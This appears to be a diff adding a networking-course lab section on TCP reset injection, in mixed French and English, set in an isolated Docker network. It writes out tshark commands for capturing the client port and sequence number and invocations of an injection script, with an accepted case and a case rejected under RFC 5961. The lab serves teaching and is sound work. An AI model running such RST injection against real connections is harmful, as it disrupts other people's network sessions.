@@ -73,6 +73,69 @@ Open and compare the following captures:
 
 ## 4. TCP Reset Injection
 
+### 4.1 Préparation
+
+Three services active on the isolated network `10.10.0.0/24` : A client (`10.10.0.10`),
+B serveur (`10.10.0.20:9000`), M/observer (`10.10.0.30`).
+
+```bash
+docker compose up -d server client observer
+docker compose ps
+```
+### 4.2 Fenêtre de tir
+
+Un RST forgé n'est accepté que si son `seq` égale le `RCV.NXT` du client
+au moment de son arrivée. Le ACK légitime du serveur fait avancer ce
+`RCV.NXT`. Pour élargir la fenêtre, on retarde l'egress du serveur :
+
+```bash
+docker compose exec server tc qdisc add dev eth0 root netem delay 1500ms
+```
+
+### 4.3 Extraction des paramètres
+
+With Wireshark, pick up on package A → B :
+
+tcp.srcport → port client (short-lived)
+tcp.ack → expected seq` of the forged RST
+
+```bash
+docker compose exec server tshark -i eth0 \
+  -f 'src host 10.10.0.10 and dst host 10.10.0.20 and tcp dst port 9000 and not tcp[13] & 7' \
+  -T fields -e tcp.srcport -e tcp.ack -E separator=, -c 1
+```
+
+### 4.4 Scenario «seq expected»
+
+```bash
+docker compose exec observer python3 -u src/rst_simulation.py \
+  --mode inject --client-port <PORT> --seq <SEQ> \
+  --sequence-mode expected --iface eth0 \
+  --send --confirm-isolated-lab
+```
+Expected result: the client raises ConnectionResetError, the server remains
+stuck on readline. RST appears in the screenshot with src=10.10.0.20
+whereas it comes from Mr.
+
+### 4.5 "Incorrect sequence" scenario (RFC 5961)
+
+Restart the client (ISN changes with each session), subject to
+New PORT/SEQ, then:
+```bash
+docker compose exec observer python3 -u src/rst_simulation.py \
+  --mode inject --client-port <PORT> --seq <SEQ> \
+  --sequence-mode wrong --iface eth0 \
+  --send --confirm-isolated-lab
+```
+Expected result: the RST is received but rejected by the client’s TCP stack, the connection continues normally.
+
+### 4.6 Automation
+The wrapper scripts/demo_injection.sh links steps 4.2 to 4.5:
+```bash
+./scripts/demo_injection.sh expected
+./scripts/demo_injection.sh wrong
+```
+
 A forged RST segment can interrupt an established TCP connection if accepted by the receiving system.
 
 Observe the instructor's demonstration and compare the network capture with the application logs.
